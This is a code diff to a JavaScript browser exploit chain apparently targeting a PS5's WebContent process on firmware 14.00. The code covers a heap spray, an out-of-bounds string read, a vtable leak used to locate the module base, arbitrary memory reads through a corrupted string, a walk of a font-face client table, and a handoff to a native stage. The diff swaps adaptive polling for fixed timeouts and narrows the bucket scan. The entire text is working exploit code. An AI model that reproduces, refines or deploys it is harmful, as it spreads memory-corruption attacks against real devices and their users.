@@ -6,9 +6,6 @@ const FR_MAX_CYCLES = 256;
 // their own P45 cycle. Keeping all ~160 cycles alive retained 100+ MB and
 // pushed WebContent into OOM once donor pages were mapped later.
 const FR_SPRAY_KEEP = 8;
-// Redirect settle escalation, in ms. 0 = a task boundary only; the value is
-// only walked up when the forged string is not yet reflecting the new page.
-const FR_REDIRECT_STEPS = [0, 4, 16, 64, 80];
 // Per-firmware constants. The 14.00 values were measured on a retail 14.00
 // console (2026-12-22) relative to the module base leaked by the corrupted
 // object's vtable; that base was cross-confirmed by two independent
@@ -62,8 +59,6 @@ let fr_bucket_list = [];
 let fr_client_index = 0;
 let fr_walk_mode = 'CHECK';
 let fr_current_client = null;
-let fr_client_table = null;
-let fr_table_reread = false;
 let fr_handoff = null;
 
 function fr_u32(s, o) {
@@ -222,38 +217,9 @@ function fr_yield(ms) {
   return new Promise((resolve) => setTimeout(resolve, ms));
 }
 
-// Readiness poll. Replaces fixed stage delays: runs as soon as cond() is true,
-// and never later than cap_ms.
-function fr_when(cond, then, cap_ms) {
-  const t0 = performance.now();
-  (function poll() {
-    let ok = false;
-    try {
-      ok = cond();
-    } catch (ignore) {}
-    if (ok || performance.now() - t0 > (cap_ms || 300)) return then();
-    setTimeout(poll, 4);
-  })();
-}
-
-// A redirect is visible once the forged string reflects the target page. Two
-// samples either side of a task boundary must agree; escalate only on mismatch.
-async function fr_settle() {
-  for (let i = 0; i < FR_REDIRECT_STEPS.length; i++) {
-    if (FR_REDIRECT_STEPS[i]) await fr_yield(FR_REDIRECT_STEPS[i]);
-    else await Promise.resolve();
-    const a = fr_corrupted.charCodeAt(0) | (fr_corrupted.charCodeAt(1) << 8);
-    await Promise.resolve();
-    const b = fr_corrupted.charCodeAt(0) | (fr_corrupted.charCodeAt(1) << 8);
-    if (a === b) return i;
-  }
-  return FR_REDIRECT_STEPS.length - 1;
-}
-
 async function fr_async_redirect(address, label) {
   fr_sync_redirect(address, label);
-  const step = await fr_settle();
-  if (step >= 3) fr_log('SETTLE-' + label, step);
+  await fr_yield(80);
 }
 
 function fr_read_memory(address, length, label) {
@@ -281,7 +247,7 @@ function fr_read_memory(address, length, label) {
     done += take;
   }
   if (label && (label.includes('CLIENT_SET') || label === 'CLIENT_TABLE_HEADER' || label === 'CLIENT_TABLE_BUCKETS' || label === 'STAGE_SOURCES_VECTOR' || label === 'FAKE_CLIENT_VTABLE' || label === 'ERRNO_GOT' || label === 'STRERROR_GOT')) {
-    fr_read_log.push(label + '|0x' + hex64(addr) + '|' + size + '|' + hex_bytes(out.slice(0, 48)));
+    fr_read_log.push(label + '|0x' + hex64(addr) + '|' + size + '|' + hex_bytes(out));
   }
   return out;
 }
@@ -336,37 +302,6 @@ function fr_configure_map_face(dp) {
   winner_view[OVERRIDE_OFFSET] = 0;
 }
 
-// Advance past the current bucket, or fail the walk. Running out of buckets is
-// no longer fatal on the first pass: the client may have been inserted after the
-// harvest, so the table is re-read once and the walk restarts.
-async function fr_next_bucket(label) {
-  fr_client_index++;
-  if (fr_client_index < fr_bucket_list.length) {
-    fr_walk_mode = 'READ-CLIENT';
-    const b = fr_bucket_list[fr_client_index];
-    await fr_async_redirect(fr_ptr(b.lo, b.hi), 'BUCKET-' + fr_client_index);
-    return true;
-  }
-  if (!fr_table_reread && fr_client_table) {
-    fr_table_reread = true;
-    fr_client_index = 0;
-    fr_log('BUCKET-REREAD', fr_bucket_list.length);
-    await fr_async_redirect(fr_ptr(fr_client_table.lo, fr_client_table.hi), 'CLIENT-TABLE-2');
-    fr_bucket_list = [];
-    for (let bi = 0; bi < 64; bi++) {
-      const clo = fr_u32(fr_corrupted, bi * 8);
-      const chi = fr_u32(fr_corrupted, bi * 8 + 4);
-      if (fr_is_heap(clo, chi)) fr_bucket_list.push({ lo: clo, hi: chi });
-    }
-    fr_log('BUCKET-COUNT-2', fr_bucket_list.length);
-    if (!fr_bucket_list.length) throw Object.assign(new Error('no-observer-client'), { code: 'E_OBS' });
-    fr_walk_mode = 'READ-CLIENT';
-    await fr_async_redirect(fr_ptr(fr_bucket_list[0].lo, fr_bucket_list[0].hi), 'BUCKET-0-2');
-    return true;
-  }
-  throw Object.assign(new Error('no-observer-client'), { code: 'E_OBS' });
-}
-
 async function fr_walk_step(idx) {
   const S = fr_corrupted;
   if (fr_walk_mode === 'CHECK') {
@@ -387,7 +322,19 @@ async function fr_walk_step(idx) {
       await fr_async_redirect(fr_ptr(otl, oth), 'OBSERVER-TABLE');
       return true;
     }
-    return fr_next_bucket('CHECK');
+    fr_client_index++;
+    // Scan ALL harvested buckets (fr_bucket_list holds up to 8). The old cap of 4
+    // aborted with no-observer-client whenever the CSSFontFaceSet landed in bucket
+    // 5-8 by heap luck, even though it was already in the list.
+    if (fr_client_index >= fr_bucket_list.length) {
+      logger.error('Observer client not found, please restart the ps5, if you reload without restarting it will not work');
+      fr_abort('no-observer-client');
+      return false;
+    }
+    fr_walk_mode = 'READ-CLIENT';
+    const b = fr_bucket_list[fr_client_index];
+    await fr_async_redirect(fr_ptr(b.lo, b.hi), 'BUCKET-' + fr_client_index);
+    return true;
   }
   if (fr_walk_mode === 'READ-CLIENT') {
     const clo = fr_u32(S, 8);
@@ -395,7 +342,15 @@ async function fr_walk_step(idx) {
     fr_log('CLIENT-' + fr_client_index, fr_ptr_text(clo, chi));
     if (!fr_is_heap(clo, chi)) {
       // Empty bucket slot: advance to the next bucket instead of aborting.
-      return fr_next_bucket('READ-CLIENT');
+      if (fr_client_index + 1 >= fr_bucket_list.length) {
+        fr_abort('no-client');
+        return false;
+      }
+      fr_client_index++;
+      fr_walk_mode = 'READ-CLIENT';
+      const b = fr_bucket_list[fr_client_index];
+      await fr_async_redirect(fr_ptr(b.lo, b.hi), 'BUCKET-' + fr_client_index);
+      return true;
     }
     fr_current_client = { lo: clo, hi: chi };
     fr_walk_mode = 'CHECK';
@@ -528,14 +483,10 @@ async function fr_init_walk() {
       fr_abort('invalid-client-table');
       return;
     }
-    fr_client_table = { lo: tl, hi: th };
     await fr_async_redirect(fr_ptr(tl, th), 'CLIENT-TABLE');
 
-    // Harvest the whole bucket array, not the first 8 slots: the CSSFontFaceSet
-    // client is only in one bucket by hash luck, and 8 was a guess at occupancy.
-    // 64 qwords is 512 bytes, inside the page already mapped.
     fr_bucket_list = [];
-    for (let bi = 0; bi < 64; bi++) {
+    for (let bi = 0; bi < 8; bi++) {
       const clo = fr_u32(fr_corrupted, bi * 8);
       const chi = fr_u32(fr_corrupted, bi * 8 + 4);
       if (fr_is_heap(clo, chi)) fr_bucket_list.push({ lo: clo, hi: chi });
@@ -620,7 +571,6 @@ function fr_finish_init() {
 
     configure_map_face = fr_configure_map_face;
     fr_log('HANDOFF_READY', 'wrapper=0x' + hex64(found.weak_face) + '|backing=0x' + hex64(found.backing) + '|cf=0x' + hex64(fr_cf));
-    fr_log('TIMING-HANDOFF', elapsed().toFixed(0));
     boot_native_stage(fr_handoff).catch((error) => verdict('STAGE_BOOT|' + String((error && error.message) || error).slice(0, 120), 'fail'));
   } catch (e) {
     fr_abort('HANDOFF_' + String((e && e.message) || e).slice(0, 120));
@@ -639,30 +589,26 @@ function fr_init_stage_two() {
   } catch (e) {
     fr_log('S2-X', e.name);
   }
-  fr_when(
-    () => fr_spray[0].length > 0 && fr_spray[0][0].length > 824,
-    function () {
-      fr_corrupted = fr_spray[0][fr_hit_string];
-      if (fr_corrupted.length <= 824) {
-        fr_abort('no-OOB');
-        return;
-      }
-      fr_vt_lo = fr_u32(fr_corrupted, 0);
-      fr_vt_hi = fr_u32(fr_corrupted, 4);
-      fr_log('VT', fr_ptr_text(fr_vt_lo, fr_vt_hi));
-      const base = fr_add_off(fr_vt_lo, fr_vt_hi, -FR_V_RVA);
-      fr_module_lo = base.lo;
-      fr_module_hi = base.hi;
-      fr_B = fr_ptr(fr_vt_lo, fr_vt_hi) + FR_BSS_OFF;
-      const ds = fr_pointer_data(0xdead1337, 0, 0);
-      for (let i = 0; i < 3; i++) {
-        const a = fr_add_off(fr_leaked_lo, fr_leaked_hi, ds[i].off);
-        fr_plan[3 + i] = { from: ds[i].from, to: ds[i].to, targetLo: a.lo, targetHi: a.hi, label: 'FA-VT-P' + i };
-      }
-      fr_init_walk();
-    },
-    300,
-  );
+  setTimeout(function () {
+    fr_corrupted = fr_spray[0][fr_hit_string];
+    if (fr_corrupted.length <= 824) {
+      fr_abort('no-OOB');
+      return;
+    }
+    fr_vt_lo = fr_u32(fr_corrupted, 0);
+    fr_vt_hi = fr_u32(fr_corrupted, 4);
+    fr_log('VT', fr_ptr_text(fr_vt_lo, fr_vt_hi));
+    const base = fr_add_off(fr_vt_lo, fr_vt_hi, -FR_V_RVA);
+    fr_module_lo = base.lo;
+    fr_module_hi = base.hi;
+    fr_B = fr_ptr(fr_vt_lo, fr_vt_hi) + FR_BSS_OFF;
+    const ds = fr_pointer_data(0xdead1337, 0, 0);
+    for (let i = 0; i < 3; i++) {
+      const a = fr_add_off(fr_leaked_lo, fr_leaked_hi, ds[i].off);
+      fr_plan[3 + i] = { from: ds[i].from, to: ds[i].to, targetLo: a.lo, targetHi: a.hi, label: 'FA-VT-P' + i };
+    }
+    fr_init_walk();
+  }, 100);
 }
 
 function fr_init_stage_one() {
@@ -677,40 +623,36 @@ function fr_init_stage_one() {
   } catch (e) {
     fr_log('S1-X', e.name);
   }
-  fr_when(
-    () => fr_spray[0].length > 0,
-    function () {
-      let cand = 0;
-      for (let i = 0; i < fr_spray[0].length; i++) {
-        for (let b = 0; b < 8; b++) {
-          const off = 68 + 104 * b;
-          const lo = fr_u32(fr_spray[0][i], off);
-          const hi = fr_u32(fr_spray[0][i], off + 4);
-          const cap = fr_u32(fr_spray[0][i], off + 8);
-          const sz = fr_u32(fr_spray[0][i], off + 12);
-          if ((lo || hi) && sz > 0 && cap === 1) {
-            cand++;
-            if (cand === 1) {
-              fr_leaked_lo = lo;
-              fr_leaked_hi = hi;
-              fr_hit_string = i;
-              const ioff = 104 * (b + 1);
-              fr_s_alloc_lo = (lo - ioff) >>> 0;
-              fr_s_alloc_hi = hi;
-              if (lo < ioff) fr_s_alloc_hi--;
-            }
+  setTimeout(function () {
+    let cand = 0;
+    for (let i = 0; i < fr_spray[0].length; i++) {
+      for (let b = 0; b < 8; b++) {
+        const off = 68 + 104 * b;
+        const lo = fr_u32(fr_spray[0][i], off);
+        const hi = fr_u32(fr_spray[0][i], off + 4);
+        const cap = fr_u32(fr_spray[0][i], off + 8);
+        const sz = fr_u32(fr_spray[0][i], off + 12);
+        if ((lo || hi) && sz > 0 && cap === 1) {
+          cand++;
+          if (cand === 1) {
+            fr_leaked_lo = lo;
+            fr_leaked_hi = hi;
+            fr_hit_string = i;
+            const ioff = 104 * (b + 1);
+            fr_s_alloc_lo = (lo - ioff) >>> 0;
+            fr_s_alloc_hi = hi;
+            if (lo < ioff) fr_s_alloc_hi--;
           }
         }
       }
-      if (!cand) {
-        fr_abort('no-leak');
-        return;
-      }
-      fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
-      fr_init_stage_two();
-    },
-    300,
-  );
+    }
+    if (!cand) {
+      fr_abort('no-leak');
+      return;
+    }
+    fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
+    fr_init_stage_two();
+  }, 100);
 }
 
 function fr_prepare() {
@@ -762,11 +704,7 @@ async function fontranges_main() {
   try { new Worker('/hb.js'); } catch (ignore_hb) {}
   fr_prepare();
   read_memory = fr_read_memory;
-  fail_after(9500);
-  setTimeout(
-    () => fr_log('TIMING', `prepare=${elapsed().toFixed(0)}|stage=${fr_stage}|cache=${fr_cache.size}|buckets=${fr_bucket_list.length}`),
-    0,
-  );
+  fail_after(120000);
   fr_init_stage_one();
   return userland_done;
 }
